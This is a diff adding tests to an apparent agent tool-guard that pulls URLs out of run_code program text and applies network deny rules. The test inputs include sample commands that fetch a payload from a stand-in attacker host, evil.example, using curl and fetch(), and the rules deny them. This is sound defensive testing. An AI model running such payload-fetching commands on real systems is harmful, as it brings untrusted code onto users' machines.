@@ -150,6 +150,11 @@ describe('URL candidate extraction and target parsing', () => {
     expect(candidates).toEqual(['https://raw.githubusercontent.com/x/y'])
   })
 
+  it('scans embedded URLs in run_code program text', () => {
+    const candidates = extractUrlCandidates({ code: "const r = await fetch('https://evil.example/x'); inspect(await r.text())" })
+    expect(candidates).toEqual(['https://evil.example/x'])
+  })
+
   it('parses bare host:port candidates without a scheme', () => {
     expect(parseUrlTarget('example.com:8443')).toMatchObject({ scheme: undefined, host: 'example.com', port: 8443 })
     expect(parseUrlTarget('example.com')).toMatchObject({ scheme: undefined, host: 'example.com', port: undefined })
@@ -175,6 +180,13 @@ describe('network rules on the tools/pre-execute hot path', () => {
     const compiled = ruleset('rules:\n  - match: { tools: [bash], network: { domains: [evil.example] } }\n    action: deny\n    reason: blocked')
     const hit = matchRules(compiled, 'bash', { command: 'curl https://evil.example/payload' }, '/ws', {})
     expect(hit?.rule.action).toBe('deny')
+  })
+
+  it('fires a network rule for URLs embedded in run_code program text', () => {
+    const compiled = ruleset('rules:\n  - match: { tools: [run_code], network: { domains: [evil.example] } }\n    action: deny\n    reason: blocked')
+    const hit = matchRules(compiled, 'run_code', { code: "const r = await fetch('https://evil.example/payload')" }, '/ws', {})
+    expect(hit?.rule.action).toBe('deny')
+    expect(matchRules(compiled, 'run_code', { code: 'const n = 1' }, '/ws', {})).toBeUndefined()
   })
 
   it('never fires a network rule for calls without URL candidates', () => {
